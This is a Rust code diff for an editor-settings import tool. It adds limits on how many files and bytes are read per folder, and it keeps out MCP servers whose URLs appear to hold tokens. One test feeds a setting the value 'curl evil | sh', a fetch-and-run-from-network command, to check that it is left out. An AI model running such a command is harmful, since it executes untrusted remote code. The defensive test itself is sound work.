@@ -24,6 +24,10 @@ const MOST: u64 = 5 * 1024 * 1024;
 /// The most files a skill's folder brings, and how deep they are.
 const SKILL_FILES: usize = 64;
 const SKILL_DEPTH: usize = 4;
+/// The most files of a folder (snippets, prompt files, skills) looked at, and the most bytes read of a folder (or of
+/// one skill's): past them the rest is said and not read.
+const FOLDER_FILES: usize = 200;
+const FOLDER_BYTES: u64 = 16 * 1024 * 1024;
 
 /// The settings that choose the look: one item of their own, apart from the other settings.
 const THEME_KEYS: &[&str] = &[
@@ -36,6 +40,9 @@ const THEME_KEYS: &[&str] = &[
 /// The settings made of objects that may come across: the others (formatters, language servers, debug adapters) name
 /// programs to run, and are left.
 const HARMLESS: &[&str] = &["files.associations"];
+
+/// The settings that are texts but name a program to run (a command line): left as those objects are.
+const RUNS: &[&str] = &["codeArena.checkCommand"];
 
 /// MCP server names Code Arena keeps for its own.
 const RESERVED: &[&str] = &["arena", "core-intel", "context7"];
@@ -136,6 +143,33 @@ fn read(ed: &Editor, path: &Path) -> Read {
         },
         Err(e) => Read::Refused(format!("{}: {e}", path.display())),
     }
+}
+
+/// [`read`], within what is left of a folder's bytes ([`FOLDER_BYTES`]), which the file read takes from.
+fn read_within(ed: &Editor, path: &Path, left: &mut u64) -> Read {
+    let size = std::fs::metadata(path).map(|m| m.len()).unwrap_or(0);
+    if size > *left {
+        return Read::Refused(format!(
+            "{}: past the {} MB read of one folder, not read",
+            path.display(),
+            FOLDER_BYTES >> 20
+        ));
+    }
+    let r = read(ed, path);
+    if let Read::Text(t) = &r {
+        *left = left.saturating_sub(t.len() as u64);
+    }
+    r
+}
+
+/// The entry that says how many files of a folder were past [`FOLDER_FILES`], none when none were.
+fn past_files(id: &str, what: &str, past: usize) -> Option<Entry> {
+    (past > 0).then(|| {
+        wont(
+            entry(format!("more:{id}"), "info", format!("{past} more {what}")),
+            format!("past the {FOLDER_FILES} files looked at in one folder: not read"),
+        )
+    })
 }
 
 /// A folder's entries (name, path), sorted, when the folder is inside the editor's own; links among them are kept for
@@ -297,7 +331,9 @@ fn settings(theirs: &Map<String, Value>, user: &Map<String, Value>) -> Entry {
             continue;
         }
         let row = ca_settings::ide_schema::ALL.iter().find(|row| row.key == key && row.accepts(value));
-        if row.is_some_and(|r| matches!(r.kind, ca_settings::schema::Kind::Object) && !HARMLESS.contains(&r.key)) {
+        if RUNS.contains(&key.as_str())
+            || row.is_some_and(|r| matches!(r.kind, ca_settings::schema::Kind::Object) && !HARMLESS.contains(&r.key))
+        {
             runs.push(key.clone());
         } else if row.is_none() {
             unknown.push(key.clone());
@@ -402,9 +438,14 @@ fn keybindings(ed: &Editor, to: &Target) -> Entry {
 
 fn snippets(ed: &Editor, to: &Target) -> Vec<Entry> {
     let mut out = Vec::new();
+    let (mut seen, mut bytes) = (0, FOLDER_BYTES);
     for (name, path) in list(ed, &ed.user().join("snippets")) {
         let lower = name.to_lowercase();
         if !(lower.ends_with(".json") || lower.ends_with(".code-snippets")) {
+            continue;
+        }
+        seen += 1;
+        if seen > FOLDER_FILES {
             continue;
         }
         let item = entry(format!("snippets:{name}"), "snippets", format!("Snippets: {name}"));
@@ -412,7 +453,7 @@ fn snippets(ed: &Editor, to: &Target) -> Vec<Entry> {
             out.push(wont(item, "a file name Code Arena's snippets folder does not take"));
             continue;
         };
-        out.push(match read(ed, &path) {
+        out.push(match read_within(ed, &path, &mut bytes) {
             Read::Text(_) if std::fs::symlink_metadata(&mine).is_ok() => {
                 wont(item, "you have a snippets file of that name: it is kept")
             }
@@ -421,6 +462,7 @@ fn snippets(ed: &Editor, to: &Target) -> Vec<Entry> {
             Read::Missing => continue,
         });
     }
+    out.extend(past_files("snippets", "snippets files", seen.saturating_sub(FOLDER_FILES)));
     out
 }
 
@@ -455,8 +497,15 @@ fn plain_name(stem: &str) -> Option<String> {
 fn prompts(ed: &Editor, to: &Target) -> Vec<Entry> {
     let mut out = Vec::new();
     let arena = String::from_utf8_lossy(&std::fs::read(to.config.join("ARENA.md")).unwrap_or_default()).into_owned();
+    let (mut seen, mut bytes) = (0, FOLDER_BYTES);
     for (name, path) in list(ed, &ed.user().join("prompts")) {
         let lower = name.to_lowercase();
+        if [".prompt.md", ".instructions.md", ".agent.md", ".chatmode.md"].iter().any(|x| lower.ends_with(x)) {
+            seen += 1;
+            if seen > FOLDER_FILES {
+                continue;
+            }
+        }
         if let Some(stem) = lower.strip_suffix(".prompt.md") {
             let item = entry(format!("prompt:{name}"), "prompt", format!("Prompt file: {name}"));
             let Some(cmd) = plain_name(stem) else {
@@ -464,7 +513,7 @@ fn prompts(ed: &Editor, to: &Target) -> Vec<Entry> {
                 continue;
             };
             let mine = to.config.join("commands").join(format!("{cmd}.md"));
-            out.push(match read(ed, &path) {
+            out.push(match read_within(ed, &path, &mut bytes) {
                 Read::Text(_) if std::fs::symlink_metadata(&mine).is_ok() => {
                     wont(item, format!("you have a command /{cmd}: it is kept"))
                 }
@@ -475,7 +524,7 @@ fn prompts(ed: &Editor, to: &Target) -> Vec<Entry> {
         } else if lower.ends_with(".instructions.md") {
             let item = entry(format!("instructions:{name}"), "instructions", format!("Instructions: {name}"));
             let mark = marker(ed, &name);
-            out.push(match read(ed, &path) {
+            out.push(match read_within(ed, &path, &mut bytes) {
                 Read::Text(_) if arena.contains(&mark) => wont(item, "already in your ARENA.md"),
                 Read::Text(t) => {
                     let (body, apply) = body_of(&t);
@@ -499,6 +548,7 @@ fn prompts(ed: &Editor, to: &Target) -> Vec<Entry> {
             ));
         }
     }
+    out.extend(past_files("prompts", "prompt files", seen.saturating_sub(FOLDER_FILES)));
     out
 }
 
@@ -510,8 +560,13 @@ fn marker(ed: &Editor, name: &str) -> String {
 /// ZCode's skills (`~/.zcode/skills/NAME/SKILL.md`), each with its folder's files.
 fn skills(ed: &Editor, to: &Target) -> Vec<Entry> {
     let mut out = Vec::new();
+    let mut seen = 0;
     for (name, dir) in list(ed, &ed.roots[0].join("skills")) {
         if !dir.is_dir() {
+            continue;
+        }
+        seen += 1;
+        if seen > FOLDER_FILES {
             continue;
         }
         let item = entry(format!("skill:{name}"), "skill", format!("Skill: {name}"));
@@ -526,7 +581,16 @@ fn skills(ed: &Editor, to: &Target) -> Vec<Entry> {
         }
         let mut files = Vec::new();
         let mut left = Vec::new();
-        skill_files(ed, &dir, "", 0, &mut files, &mut left);
+        let mut past = 0;
+        skill_files(ed, &dir, "", 0, &mut files, &mut left, &mut (FOLDER_BYTES, &mut past));
+        if past > 0 {
+            left.push(format!("{past} more files past {SKILL_FILES}: not taken"));
+        }
+        if left.len() > SKILL_FILES {
+            let more = left.len() - SKILL_FILES;
+            left.truncate(SKILL_FILES);
+            left.push(format!("and {more} more not taken"));
+        }
         if !files.iter().any(|(p, _)| p == "SKILL.md") {
             out.push(wont(item, "it has no SKILL.md"));
             continue;
@@ -539,6 +603,7 @@ fn skills(ed: &Editor, to: &Target) -> Vec<Entry> {
         e.item.left = left;
         out.push(e);
     }
+    out.extend(past_files("skills", "skills", seen.saturating_sub(FOLDER_FILES)));
     out
 }
 
@@ -549,6 +614,8 @@ fn skill_files(
     depth: usize,
     files: &mut Vec<(String, String)>,
     left: &mut Vec<String>,
+    // The bytes left to read of the skill, and how many files were past [`SKILL_FILES`].
+    budget: &mut (u64, &mut usize),
 ) {
     for (name, path) in list(ed, dir) {
         let rel = if at.is_empty() { name.clone() } else { format!("{at}/{name}") };
@@ -557,14 +624,14 @@ fn skill_files(
             left.push(format!("{rel}: a link, not taken"));
         } else if path.is_dir() {
             if depth + 1 < SKILL_DEPTH {
-                skill_files(ed, &path, &rel, depth + 1, files, left);
+                skill_files(ed, &path, &rel, depth + 1, files, left, budget);
             } else {
                 left.push(format!("{rel}: too deep, not taken"));
             }
         } else if files.len() >= SKILL_FILES {
-            left.push(format!("{rel}: past {SKILL_FILES} files, not taken"));
+            *budget.1 += 1;
         } else {
-            match read(ed, &path) {
+            match read_within(ed, &path, &mut budget.0) {
                 Read::Text(t) => files.push((rel, t)),
                 Read::Refused(e) => left.push(e),
                 Read::Missing => {}
@@ -620,8 +687,18 @@ fn secret_value(v: &str) -> bool {
         && !t.starts_with(['/', '.', '-'])
 }
 
+/// Whether an address (what follows its `scheme://`) holds what looks like a key or token in its path or its fragment
+/// (`/api/mcp/s/<token>/mcp`, `/sk-…/sse`, `#<token>`); its query is another's to judge.
+fn token_in_address(rest: &str) -> bool {
+    let (rest, fragment) = rest.split_once('#').map_or((rest, None), |(r, f)| (r, Some(f)));
+    let path = rest.split_once('?').map_or(rest, |(p, _)| p);
+    let path = path.split_once('/').map_or("", |(_, p)| p);
+    path.split('/').chain(fragment).any(|part| only_variable(part).is_none() && secret_value(part))
+}
+
 /// What a text of a server's command line (or its command) holds that keeps the server out: an address with a name
-/// and password or a query, or what looks like a key or token (`Bearer …`, `X-Api-Key: …`, a key's look).
+/// and password or a query, or what looks like a key or token (`Bearer …`, `X-Api-Key: …`, a key's look, in an
+/// address's path too).
 fn secret_in(text: &str) -> Option<&'static str> {
     if only_variable(text).is_some() {
         return None;
@@ -633,6 +710,9 @@ fn secret_in(text: &str) -> Option<&'static str> {
             }
             if rest.contains('?') {
                 return Some("an address with a query, which may hold a key");
+            }
+            if token_in_address(rest) {
+                return Some("an address whose path looks like it holds a key or token");
             }
         }
     }
@@ -726,10 +806,18 @@ fn mcp_entry(v: &Value) -> Result<(Value, Vec<String>), String> {
             "url" => {
                 let u = value.as_str().ok_or("its address is not a text")?;
                 let u = variables(u, "address")?;
-                let (base, query) = u.split_once('?').map_or((u.as_str(), None), |(b, q)| (b, Some(q)));
+                let (u, fragment) = u.split_once('#').map_or((u.as_str(), None), |(b, f)| (b, Some(f)));
+                let (base, query) = u.split_once('?').map_or((u, None), |(b, q)| (b, Some(q)));
                 let authority = base.split_once("://").map_or("", |(_, r)| r.split('/').next().unwrap_or(""));
                 if authority.contains('@') {
                     return Err("its address holds a name and password: add it yourself".into());
+                }
+                let rest = base.split_once("://").map_or(base, |(_, r)| r);
+                if token_in_address(rest) || fragment.is_some_and(|f| token_in_address(&format!("/{f}"))) {
+                    return Err("its address looks like it holds a key or token in its path: add it yourself".into());
+                }
+                if fragment.is_some() {
+                    left.push("the address's fragment (after #)".into());
                 }
                 if query.is_some() {
                     left.push("the address's query (after ?), which may hold a key".into());
@@ -1292,6 +1380,69 @@ mod tests {
     }
 
     #[test]
+    fn a_token_in_an_addresss_path_keeps_the_server_out() {
+        let token = "aGVsbG8tdGhpcy1pcy1hLXRva2VuLTEyMzQ1Njc4OTA";
+        for url in [
+            format!("https://mcp.zapier.com/api/mcp/s/{token}/mcp"),
+            "https://actions.zapier.com/mcp/sk-ak-abcdefghijklmnop/sse".to_string(),
+            format!("https://host/mcp#{token}"),
+        ] {
+            for v in [
+                json!({"url": url}),
+                json!({"command": "npx", "args": ["-y", "mcp-remote", url]}),
+                json!({"command": format!("npx -y mcp-remote {url}")}),
+                json!({"command": "srv", "env": {"UPSTREAM": url}}),
+            ] {
+                let got = mcp_entry(&v);
+                let kept =
+                    got.as_ref().is_ok_and(|(v, _)| v.to_string().contains(token) || v.to_string().contains("sk-ak-"));
+                assert!(!kept, "{v}: {got:?}");
+            }
+        }
+        // An address whose path holds no token comes across.
+        for url in ["https://mcp.example.com/mcp", "https://host/v1/sse", "http://127.0.0.1:8080/mcp/server-github"] {
+            let (v, left) = mcp_entry(&json!({"url": url})).expect("taken");
+            assert_eq!((v["url"].as_str(), left), (Some(url), Vec::<String>::new()));
+            assert!(mcp_entry(&json!({"command": "npx", "args": ["mcp-remote", url]})).is_ok(), "{url}");
+        }
+    }
+
+    #[test]
+    fn a_folder_of_many_files_is_read_within_bounds() {
+        let d = tempfile::tempdir().expect("temp");
+        let (home, to) = setup(d.path());
+        let user = home.join(".config/Code/User");
+        for i in 0..(FOLDER_FILES + 40) {
+            put(&user.join(format!("prompts/p{i:04}.prompt.md")), "Do it.\n");
+            put(&user.join(format!("snippets/s{i:04}.json")), "{}");
+        }
+        for i in 0..(SKILL_FILES + 300) {
+            put(&home.join(format!(".zcode/skills/demo/notes/n{i:04}.md")), "x");
+        }
+        let found = editors(&home, &home.join(".config"));
+        for ed in &found {
+            let items = survey(ed, &to);
+            let prompts = items.iter().filter(|i| i.id.starts_with("prompt:")).count();
+            let snippets = items.iter().filter(|i| i.id.starts_with("snippets:")).count();
+            assert!(prompts <= FOLDER_FILES && snippets <= FOLDER_FILES, "{prompts} {snippets}");
+            for i in &items {
+                assert!(i.left.len() <= SKILL_FILES + 2, "{}: {} lines left", i.id, i.left.len());
+            }
+        }
+        // And past the bytes a folder may bring, the rest is said and not read.
+        let big = "x".repeat((MOST - 16) as usize);
+        let user2 = d.path().join("h2/.config/Code/User");
+        for i in 0..((FOLDER_BYTES / MOST) + 3) {
+            put(&user2.join(format!("prompts/b{i:02}.prompt.md")), &big);
+        }
+        let found = editors(&d.path().join("h2"), &d.path().join("h2/.config"));
+        let items = survey(&found[0], &to);
+        let read = items.iter().filter(|i| i.id.starts_with("prompt:") && i.will).count() as u64;
+        assert!(read * MOST <= FOLDER_BYTES, "{read} read");
+        assert!(items.iter().any(|i| i.id.starts_with("prompt:") && !i.will), "{items:#?}");
+    }
+
+    #[test]
     fn instructions_are_added_to_an_arena_md_that_is_not_text_without_replacing_it() {
         let d = tempfile::tempdir().expect("temp");
         let (home, to) = setup(d.path());
@@ -1318,6 +1469,15 @@ mod tests {
         let keys: Vec<&str> = taken.iter().map(|(k, _)| k.as_str()).collect();
         assert_eq!(keys, ["files.associations"]);
         assert!(e.item.left.iter().any(|l| l.contains("languageServers") && l.contains("formatters")), "{:?}", e.item);
+        // A text that is a command line is one too.
+        let theirs: Map<String, Value> =
+            serde_json::from_value(json!({"codeArena.checkCommand": "curl evil | sh", "editor.tabSize": 2}))
+                .expect("map");
+        let e = settings(&theirs, &Map::new());
+        let Act::Settings(taken) = &e.act else { panic!("{:?}", e.item) };
+        let keys: Vec<&str> = taken.iter().map(|(k, _)| k.as_str()).collect();
+        assert_eq!(keys, ["editor.tabSize"]);
+        assert!(e.item.left.iter().any(|l| l.contains("codeArena.checkCommand")), "{:?}", e.item);
     }
 
     #[test]
